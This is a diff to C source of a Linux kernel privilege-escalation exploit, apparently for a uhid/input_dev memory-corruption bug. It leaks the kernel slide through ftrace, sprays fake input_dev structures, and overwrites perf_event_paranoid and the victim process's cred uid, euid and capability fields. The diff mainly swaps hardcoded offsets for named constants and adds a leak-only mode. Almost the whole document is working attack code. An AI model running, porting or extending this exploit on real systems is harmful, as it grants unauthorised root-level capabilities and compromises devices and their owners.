@@ -4,13 +4,13 @@
  *
  *  - slide: raw ftrace call_site (input_allocate_device's kmalloc 1592)
  *  - window: kcmp KCMP_VM hold (hold.c), victim frozen in exec_mmap
- *  - cred:   last kmem_cache_alloc(0xb8) by the victim at
- *            prepare_creds+0x2c
+ *  - cred:   last kmem_cache_alloc(CRED_REQ) by the victim at
+ *            prepare_creds return site (SITE_CRED)
  *  - write:  99491 fake input_dev; zero word (evbit 0x21, no switch
  *            event) or fixed word (evbit 0x20, switch event only, the
  *            SYN gate rejects EV_SYN so input_pass_values is never hit)
  *
- * caps: cred+0x3e/+0x42/+0x46 -> cap_effective=0x0005000e0005000e,
+ * caps: cred+cap_eff-2/+2/+6 -> cap_effective=0x0005000e0005000e,
  *       cap_bset=0xe
  */
 #define _GNU_SOURCE
@@ -431,7 +431,7 @@ static void slide_cb(const unsigned char *p, size_t total, void *ctx)
     struct slide_ctx *c = ctx;
 
     (void)total;
-    if (u64(p, 24) == 1592 && u64(p, 32) == 2048) {
+    if (u64(p, 24) == INPUT_DEV_REQ && u64(p, 32) == INPUT_DEV_ALLOC) {
         c->site = u64(p, 8);
         c->hits++;
     }
@@ -509,7 +509,7 @@ static void cred_cb(const unsigned char *p, size_t total, void *ctx)
         return;
     if (u64(p, 8) != c->site)
         return;
-    if (u64(p, 24) != 0xb8ULL || u64(p, 32) != 0xc0ULL)
+    if (u64(p, 24) != CRED_REQ || u64(p, 32) != CRED_ALLOC)
         return;
     if ((u64(p, 16) >> 48) != 0xffffULL)
         return;
@@ -815,8 +815,8 @@ static unsigned long long find_cred_scan(int pid, unsigned long long slide)
                 }
                 if (u64(raw, i) != site)
                     continue;
-                if (u64(raw, i + 16) != 0xb8ULL ||
-                    u64(raw, i + 24) != 0xc0ULL)
+                if (u64(raw, i + 16) != CRED_REQ ||
+                    u64(raw, i + 24) != CRED_ALLOC)
                     continue;
                 if ((u64(raw, i + 8) >> 48) != 0xffffULL)
                     continue;
@@ -852,7 +852,7 @@ static void sig_cb(const unsigned char *p, size_t total, void *ctx)
     (void)total;
     if (u32(p, 4) != (unsigned)c->pid)
         return;
-    if (u64(p, 24) != 1120ULL)
+    if (u64(p, 24) != SIGNAL_STRUCT_SIZE)
         return;
     if ((u64(p, 16) >> 48) != 0xffffULL)
         return;
@@ -896,10 +896,14 @@ static unsigned long long find_cred_text(pid_t victim)
     while (fgets(line, sizeof(line), f)) {
         char *p;
 
-        if (!strstr(line, "prepare_creds+0x2c"))
+        if (!strstr(line, "prepare_creds+"))
             continue;
-        if (!strstr(line, "bytes_req=184"))
-            continue;
+        {
+            char rtag[32];
+            snprintf(rtag, sizeof(rtag), "bytes_req=%llu", CRED_REQ);
+            if (!strstr(line, rtag))
+                continue;
+        }
         if (!strstr(line, tag))
             continue;
         p = strstr(line, "ptr=");
@@ -1021,7 +1025,7 @@ static int exploit_main(int argc, char **argv)
      * Set CAPONLY=0 to attempt cred uid/gid zeroing via the primitive. */
     if (!getenv("CAPONLY")) setenv("CAPONLY", "1", 0);
     setenv("SELINUX", "1", 1);
-    setenv("CHILD_KSU", "1", 1);
+    if (getenv("CVE99491_MODULE")) setenv("CHILD_KSU", "1", 1); else setenv("CVE99491_CREDONLY", "1", 1);
     setenv("UVMS", "40000", 1);
     setenv("HOLDN", "128", 1);
     if (argc > 1 && !strcmp(argv[1], "xsleep")) {
@@ -1044,6 +1048,10 @@ static int exploit_main(int argc, char **argv)
         return 1;
     }
     g_slide = slide;
+    if (getenv("LEAKONLY")) {
+        printf("[leakonly] slide=%#llx paranoid_addr=%#llx\n", slide, SITE_PARANOID + slide);
+        return 0;
+    }
     ctl = SITE_PARANOID + slide;
     printf("[ch] ctl=%#llx paranoid before=%d\n", ctl,
            read_int_file("/proc/sys/kernel/perf_event_paranoid"));
@@ -1076,8 +1084,8 @@ static int exploit_main(int argc, char **argv)
                 if (n3 <= 0)
                     continue;
                 for (size_t i3 = 32; i3 + 32 <= (size_t)n3; i3 += 4) {
-                    if (u64(raw3, i3 + 16) == 1592ULL &&
-                        u64(raw3, i3 + 24) == 2048ULL &&
+                    if (u64(raw3, i3 + 16) == INPUT_DEV_REQ &&
+                        u64(raw3, i3 + 24) == INPUT_DEV_ALLOC &&
                         (u64(raw3, i3 + 8) >> 48) == 0xffffULL) {
                         g_ftA = u64(raw3, i3 + 8);
                         g_ftCand[g_ftN < 4 ? g_ftN : 3] = g_ftA; if (g_ftN < 4) g_ftN++; printf("[sw] input_dev cand=%#llx", g_ftA); puts("");
@@ -1213,7 +1221,7 @@ static int exploit_main(int argc, char **argv)
     close(ft1);
     ft1 = -1;
     spray_drain();
-    build_fixed(buf, SITE_PARANOID + 4 + slide, value);
+    build_fixed(buf, SITE_PARANOID + 0x30 + slide, value);
     spray_spread(2048, 40, buf);
     uhid_input_raw(fp1, rep, sizeof(rep));
     usleep(120000);
@@ -1221,7 +1229,7 @@ static int exploit_main(int argc, char **argv)
     close(ft2);
     ft2 = -1;
     spray_drain();
-    build_fixed(buf, SITE_PARANOID + 4 + slide, value);
+    build_fixed(buf, SITE_PARANOID + 0x30 + slide, value);
     spray_spread(2048, 40, buf);
     uhid_input_raw(fp2, rep, sizeof(rep));
     usleep(120000);
@@ -1374,8 +1382,12 @@ static int exploit_main(int argc, char **argv)
             tf = fopen(TR "/trace", "r");
             if (tf) {
                 while (fgets(tl, sizeof(tl), tf) && shown < 30) {
-                    if (strstr(tl, "bytes_req=184") ||
-                        strstr(tl, "bytes_req=1592") ||
+                    char rtag2[32];
+                    snprintf(rtag2, sizeof(rtag2), "bytes_req=%llu", CRED_REQ);
+                    char itag2[32];
+                    snprintf(itag2, sizeof(itag2), "bytes_req=%llu", INPUT_DEV_REQ);
+                    if (strstr(tl, rtag2) ||
+                        strstr(tl, itag2) ||
                         strstr(tl, "prepare_creds") ||
                         strstr(tl, "prepare_ro_creds") ||
                         strstr(tl, "kdp_") || strstr(tl, "ro_cred")) {
@@ -1609,7 +1621,7 @@ static int exploit_main(int argc, char **argv)
                     for (size_t i2 = 32; i2 + 32 <= (size_t)n2; i2 += 4) {
                         if (u32(rd, i2 - 4) != (unsigned)victim)
                             continue;
-                        if (u64(rd, i2 + 16) != 184ULL &&
+                        if (u64(rd, i2 + 16) != CRED_REQ &&
                             u64(rd, i2 + 16) != 216ULL)
                             continue;
                         printf("[cd2] pid=%u site=%#llx req=%llu alloc=%llu ptr=%#llx",
@@ -1684,9 +1696,11 @@ static int exploit_main(int argc, char **argv)
             int n = 0;
             long dl;
             int caponly = getenv("CAPONLY") ? atoi(getenv("CAPONLY")) : 0;
-            static const unsigned long long zoff[5] = { 0x08, 0x10, 0x18, 0x20, 0x28 };
-            static const unsigned long long foff[10] = {
-                0x30, 0x32, 0x38, 0x3a, 0x40, 0x42, 0x48, 0x4a, 0x50, 0x52
+            unsigned long long zoff[5] = { CRED_UID, CRED_UID + 4, CRED_UID + 8, CRED_UID + 12, CRED_EUID };
+            unsigned long long foff[10] = {
+                CRED_CAP_INH, CRED_CAP_INH + 2, CRED_CAP_PRM, CRED_CAP_PRM + 2,
+                CRED_CAP_EFF, CRED_CAP_EFF + 2, CRED_CAP_BSET, CRED_CAP_BSET + 2,
+                CRED_CAP_AMB, CRED_CAP_AMB + 2
             };
 
             printf("[rw] caponly=%d rootw=%d\n", caponly, getenv("ROOTW") ? 1 : 0);
@@ -1783,7 +1797,7 @@ static int exploit_main(int argc, char **argv)
             char rb[128];
             int n = 0;
             long dl;
-            int hv = store_verified(fp, buf, cred + 0x18, 1, value);
+            int hv = store_verified(fp, buf, cred + CRED_EUID, 1, value);
 
             printf("[o18] euid store fixed verified=%d", hv);
             puts("");
@@ -1867,7 +1881,7 @@ static int exploit_main(int argc, char **argv)
                  * zero@paranoid, fixed@mlock */
                 int zero = (u == 1 || u == 4);
                 int at_par = (u == 2 || u == 4);
-                unsigned long long tgt = par + (at_par ? 0 : 4);
+                unsigned long long tgt = par + (at_par ? 0 : 0x30);
 
                 spray_drain();
                 if (zero)
@@ -1900,7 +1914,7 @@ static int exploit_main(int argc, char **argv)
             printf("[wt] pre-window mlock=%d winpair=%d", pre, wp);
             puts("");
             spray_drain();
-            build_fixed(buf, SITE_PARANOID + slide + 4, value);
+            build_fixed(buf, SITE_PARANOID + slide + 0x30, value);
             spray_spread(2048, 40, buf);
             uhid_input_raw(wfd, rep, sizeof(rep));
             usleep(300000);
@@ -1908,7 +1922,7 @@ static int exploit_main(int argc, char **argv)
                    read_int_file("/proc/sys/kernel/perf_event_mlock_kb"));
             puts("");
             spray_drain();
-            build_zero(buf, SITE_PARANOID + slide + 4, value);
+            build_zero(buf, SITE_PARANOID + slide + 0x30, value);
             spray_spread(2048, 40, buf);
             uhid_input_raw(wfd, rep, sizeof(rep));
             usleep(300000);
@@ -1941,10 +1955,10 @@ static int exploit_main(int argc, char **argv)
         char rb[128];
         int n = 0;
         long dl;
-        static const unsigned long long offs[5] = { 0x08, 0x10, 0x18, 0x20, 0x4a };
+        unsigned long long offs[5] = { CRED_UID, CRED_EUID - 8, CRED_EUID, CRED_FSUID, CRED_CAP_BSET + 2 };
 
         {
-            int hv = spray_verify(buf, SITE_PARANOID + slide + 4, 0, value);
+            int hv = spray_verify(buf, SITE_PARANOID + slide + 0x30, 0, value);
 
             uhid_input_raw(fp, rep, sizeof(rep));
             usleep(300000);
@@ -1953,7 +1967,7 @@ static int exploit_main(int argc, char **argv)
         }
         puts("");
         {
-            int hv = spray_verify(buf, SITE_PARANOID + slide + 4, 1, value);
+            int hv = spray_verify(buf, SITE_PARANOID + slide + 0x30, 1, value);
 
             uhid_input_raw(fp, rep, sizeof(rep));
             usleep(300000);
@@ -1962,14 +1976,14 @@ static int exploit_main(int argc, char **argv)
         }
         puts("");
         if (getenv("UNS0")) {
-            int hv = store_verified(fp, buf, cred + 0x90, 1, value);
+            int hv = store_verified(fp, buf, cred + 0x88, 1, value);
 
             printf("[ut] store @0x90 (user_ns) fixed=1 verified=%d", hv);
             puts("");
         } else {
         for (int u = 0; u < 5; u++) {
-            int fx = offs[u] == 0x4a ||
-                     (offs[u] == 0x18 && getenv("UIDFIX")) ||
+            int fx = offs[u] == CRED_CAP_BSET + 2 ||
+                     (offs[u] == CRED_EUID && getenv("UIDFIX")) ||
                      getenv("ALLFIX");
             int hv = store_verified(fp, buf, cred + offs[u], fx, value);
 
@@ -1981,7 +1995,7 @@ static int exploit_main(int argc, char **argv)
         if (getenv("SETTLE"))
             usleep(2000000);
         spray_drain();
-        build_zero(buf, SITE_PARANOID + slide + 4, value);
+        build_zero(buf, SITE_PARANOID + slide + 0x30, value);
         spray_spread(2048, 40, buf);
         uhid_input_raw(fp, rep, sizeof(rep));
         usleep(300000);
@@ -2016,7 +2030,7 @@ static int exploit_main(int argc, char **argv)
         long dl;
 
         spray_drain();
-        build_fixed(buf, cred + 0x4a, value);
+        build_fixed(buf, cred + CRED_CAP_BSET + 2, value);
         spray_spread(2048, 40, buf);
         uhid_input_raw(fp, rep, sizeof(rep));
         usleep(300000);
@@ -2048,19 +2062,19 @@ static int exploit_main(int argc, char **argv)
         int ws = 0;
 
         spray_drain();
-        build_fixed(buf, SITE_PARANOID + 4 + slide, value);
+        build_fixed(buf, SITE_PARANOID + 0x30 + slide, value);
         spray_spread(2048, 40, buf);
         uhid_input_raw(fp, rep, sizeof(rep));
         usleep(300000);
         printf("[dbg2] in-window fixed mlock -> %d\n",
                read_int_file("/proc/sys/kernel/perf_event_mlock_kb"));
         spray_drain();
-        build_zero(buf, cred + 0x18, value);
+        build_zero(buf, cred + CRED_EUID, value);
         spray_spread(2048, 40, buf);
         uhid_input_raw(fp, rep, sizeof(rep));
         usleep(300000);
         spray_drain();
-        build_zero(buf, cred + 0x20, value);
+        build_zero(buf, cred + CRED_FSUID, value);
         spray_spread(2048, 40, buf);
         uhid_input_raw(fp, rep, sizeof(rep));
         usleep(300000);
@@ -2081,17 +2095,17 @@ static int exploit_main(int argc, char **argv)
         printf("[ch] caps stores");
         puts("");
         spray_drain();
-        build_fixed(buf, cred + 0x3e, value);
+        build_fixed(buf, cred + CRED_CAP_EFF - 2, value);
         spray_spread(2048, 40, buf);
         uhid_input_raw(fp, rep, sizeof(rep));
         usleep(300000);
         spray_drain();
-        build_fixed(buf, cred + 0x42, value);
+        build_fixed(buf, cred + CRED_CAP_EFF + 2, value);
         spray_spread(2048, 40, buf);
         uhid_input_raw(fp1, rep, sizeof(rep));
         usleep(300000);
         spray_drain();
-        build_fixed(buf, cred + 0x46, value);
+        build_fixed(buf, cred + CRED_CAP_EFF + 6, value);
         spray_spread(2048, 40, buf);
         uhid_input_raw(fp2, rep, sizeof(rep));
         usleep(300000);
